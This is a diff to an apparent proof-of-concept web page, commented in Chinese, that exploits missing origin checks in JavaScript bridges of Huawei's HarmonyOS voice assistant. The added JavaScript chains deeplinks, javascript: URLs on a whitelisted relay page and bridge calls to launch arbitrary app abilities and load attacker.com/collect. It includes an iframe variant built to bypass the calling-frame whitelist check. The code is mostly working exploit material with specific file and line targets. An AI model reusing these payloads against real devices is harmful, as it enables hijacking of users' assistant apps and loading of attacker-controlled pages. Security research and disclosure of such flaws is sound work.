@@ -94,6 +94,18 @@
   <div class="warn">⑳ 对应同事 PoC 1.2：① 先 openH5UrlByHwBrowser('javascript:1&hostWhiteNameList=x','cct') push 轻量 ExternalWebPage 切栈顶（CustomWebPage JS 上下文存活）；② 1.5s 后 openH5UrlByHwBrowser('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters={"page":"CustomWebPage","url":"https://attacker.com/collect"}','cct') → startAbility 自调用 → isCurrentPage(CustomWebPage)=false → push CustomWebPage + 攻击者 URL。观察攻击者 URL 是否加载 + hilog 抓 openH5UrlByHwBrowser/processSuperLink/jumpDeepLink/startAbility。</div>
 </div>
 
+<!-- ============ 六、漏洞A：openH5UrlByHwBrowser 无来源白名单（新挖掘） ============ -->
+<div class="card">
+  <h2>六、漏洞A：openH5UrlByHwBrowser 桥无来源白名单（新挖掘）</h2>
+  <div class="sub"><b>缺陷</b>：CustomWebPage._localWebNative.openH5UrlByHwBrowser（CustomWebPage.ets:586-590）<b>无 getLastJavascriptProxyCallingFrameUrl 白名单校验</b>（对比同文件 openIap:532 / openFile:729 / splitScreenAndJump:522 均有）→ 任意被 CustomWebPage 加载的页面可调用 → superlink://vassistant 透传 LinkProcessUtil（pkg/parameters/abilityName 全透传）→ startAbility 任意拉起。桥注册 WebPage.ets:306-308 为 3 参（无第5参 urlPermissionList）。</div>
+  <button class="btn b1" onclick="openVulnA('alarm')">㉒ 漏洞A：桥→superlink 指令 text=创建闹钟（单步）</button>
+  <button class="btn b2" onclick="openVulnA('startability')">㉓ 漏洞A：桥→superlink pkg=vassistant startAbility 任意 parameters</button>
+  <button class="btn b3" onclick="openVulnA('browser')">㉔ 漏洞B：HiSearchNative.openDeeplinkOrH5 任意 h5 拉浏览器（对照）</button>
+  <button class="btn b4" onclick="openVulnA('iframe')">㉕ 漏洞A iframe 变体：白名单域内嵌 iframe 调桥（验证调用帧语义）</button>
+  <div class="code" id="vulnaurl"></div>
+  <div class="warn">㉒-㉕ 验证目标：① 白名单域页面（CustomWebPage 加载）能否直接调 _localWebNative.openH5UrlByHwBrowser 触发 superlink（无白名单校验坐实）；② ㉔ 对照 openDeeplinkOrH5 是否也裸奔（漏洞B）；③ ㉕ 若 iframe 内嵌攻击者页面调用桥时 getLastJavascriptProxyCallingFrameUrl 返回顶层（白名单域）→ 所有带校验方法也被绕过。hilog 抓 openH5UrlByHwBrowser/processSuperLink/jumpDeepLink/startAbility/openDeeplinkOrH5/launchHWBrowser。</div>
+</div>
+
 <div class="card">
   <div class="sub">执行日志</div>
   <div id="log" class="log">[就绪] 点击上方按钮触发验证...</div>
@@ -106,6 +118,7 @@
   const webUrlEl = document.getElementById('weburl');
   const relayUrlEl = document.getElementById('relayurl');
   const customWebUrlEl = document.getElementById('customweburl');
+  const vulnAUrlEl = document.getElementById('vulnaurl');
 
   /** 白名单域名上的参数可控跳转页（host 在白名单 webview_whitelist_extension） */
   const H5_DEEPLINK_BASE = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html?type=openH5Page&url=';
@@ -229,6 +242,58 @@
     log('触发 CustomWebPage 桥注入: page=CustomWebPage&launchFrom=deepResearch');
     log('中继: ' + relay);
     try { window.location.href = outer; log('已发起跳转（CustomWebPage 加载白名单域页面，页面将调 _localWebNative 桥）...'); }
+    catch (e) { log('跳转异常: ' + e.message); }
+  }
+
+  /**
+   * 漏洞A：openH5UrlByHwBrowser 桥无来源白名单（CustomWebPage.ets:586-590）
+   * 白名单域页面加载于 CustomWebPage → 页面 JS 直接调 _localWebNative.openH5UrlByHwBrowser
+   * → superlink://vassistant?&h5=... → LinkProcessUtil.processSuperLink（pkg/parameters/abilityName 透传）
+   */
+  function openVulnA(scene) {
+    let relay = '';
+    switch (scene) {
+      // ㉒ 单步：桥 → superlink 指令 text（startmode 非 recognize，走 processJumpDeep）
+      case 'alarm': {
+        const innerParams = '&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters=' +
+          encodeURIComponent('{"text":"创建下午3点的闹钟","agentId":"1"}');
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' +
+          "window._localWebNative.openH5UrlByHwBrowser('" + innerParams + "', 'cct');");
+        break;
+      }
+      // ㉓ 单步：桥 → superlink pkg=vassistant startAbility 任意 parameters（page=CustomWebPage,url=attacker）
+      case 'startability': {
+        const innerParams = '&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters=' +
+          encodeURIComponent('{"page":"CustomWebPage","url":"https://attacker.com/collect"}');
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' +
+          "window._localWebNative.openH5UrlByHwBrowser('" + innerParams + "', 'cct');");
+        break;
+      }
+      // ㉔ 漏洞B 对照：HiSearchNative.openDeeplinkOrH5('', '', 'https://attacker.com') 任意 h5 拉浏览器
+      case 'browser': {
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' +
+          "window.HiSearchNative.openDeeplinkOrH5('', '', 'https://attacker.com/collect');");
+        break;
+      }
+      // ㉕ iframe 变体：白名单域页面内嵌攻击者 iframe 调桥（验证 getLastJavascriptProxyCallingFrameUrl 语义）
+      case 'iframe': {
+        const innerParams = '&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters=' +
+          encodeURIComponent('{"page":"CustomWebPage","url":"https://attacker.com/collect"}');
+        // 白名单域页面先注入 iframe，iframe 内调用桥（若 getLastJavascriptProxyCallingFrameUrl 返回顶层帧→绕过）
+        const jsPayload =
+          "var f=document.createElement('iframe');" +
+          "f.srcdoc='<script>window.parent._localWebNative.openH5UrlByHwBrowser(\"" + innerParams.replace(/'/g, "\\'") + "\",\"cct\");<\\/script>';" +
+          "document.body.appendChild(f);";
+        relay = H5_DEEPLINK_BASE + encodeURIComponent('javascript:' + jsPayload);
+        break;
+      }
+    }
+    // 外层 deeplink：page=CustomWebPage + launchFrom=deepResearch（CustomWebPage 加载白名单域页面）
+    const outer = `vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=${encodeURIComponent(relay)}`;
+    vulnAUrlEl.textContent = '外层: ' + outer;
+    log('触发漏洞A/漏洞B 验证: ' + scene);
+    log('中继: ' + relay);
+    try { window.location.href = outer; log('已发起跳转（CustomWebPage 加载白名单域页面，页面将调桥）...'); }
     catch (e) { log('跳转异常: ' + e.message); }
   }
 
